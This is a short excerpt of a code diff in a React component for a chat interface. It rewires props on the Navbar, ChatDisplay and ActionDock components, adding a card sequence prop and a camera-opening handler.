         <WaveCanvas phase={phase} ribbonSplit={effectiveSplit} isAppMuted={isAppMuted} />
 
-        <Navbar theme={theme} isDark={isDark} onToggleTheme={handleToggleTheme} ribbonSplit={effectiveSplit} isAppMuted={isAppMuted} isCameraMode={isCameraMode} onOpenModal={setActiveModal} activeModal={activeModal} onLogout={onLogout} />
+        <Navbar theme={theme} isDark={isDark} onToggleTheme={handleToggleTheme} ribbonSplit={effectiveSplit} isAppMuted={isAppMuted} isCameraMode={isCameraMode} onOpenModal={handleOpenModal} activeModal={activeModal} onLogout={onLogout} />
 
-        <ChatDisplay theme={theme} showGreeting={showGreeting} isCameraMode={isCameraMode} greetingText={greetingText} userName={userName} handleRandomQuerySelect={handleRandomQuerySelect} showQuery={showQuery} effectiveSplit={effectiveSplit} currentPrompt={currentPrompt} currentResponse={currentResponse} phase={phase} typing={typing} handleTypingDone={handleTypingDone} currentCard={currentCard} />
+        <ChatDisplay theme={theme} showGreeting={showGreeting} isCameraMode={isCameraMode} greetingText={greetingText} userName={userName} handleRandomQuerySelect={handleRandomQuerySelect} showQuery={showQuery} effectiveSplit={effectiveSplit} currentPrompt={currentPrompt} currentResponse={currentResponse} phase={phase} typing={typing} handleTypingDone={handleTypingDone} currentCard={currentCard} cardSeq={cardSeq} />
 
-        <ActionDock theme={theme} showInput={showInput} isCameraMode={isCameraMode} uploadedImage={uploadedImage} setUploadedImage={setUploadedImage} fileInputRef={fileInputRef} handleFileChange={handleFileChange} inputValue={inputValue} setInputValue={setInputValue} handleTextSubmit={handleTextSubmit} setIsDockHovered={setIsDockHovered} isDockExpanded={isDockExpanded} setShowInput={setShowInput} phase={phase} handleOrbTap={handleOrbTap} setIsCameraMode={setIsCameraMode} isAppMuted={isAppMuted} />
+        <ActionDock theme={theme} showInput={showInput} isCameraMode={isCameraMode} uploadedImage={uploadedImage} setUploadedImage={setUploadedImage} fileInputRef={fileInputRef} handleFileChange={handleFileChange} inputValue={inputValue} setInputValue={setInputValue} handleTextSubmit={handleTextSubmit} setIsDockHovered={setIsDockHovered} isDockExpanded={isDockExpanded} setShowInput={setShowInput} phase={phase} handleOrbTap={handleOrbTap} onOpenCamera={handleOpenCamera} isAppMuted={isAppMuted} />
       </motion.div>
     </div>
   );
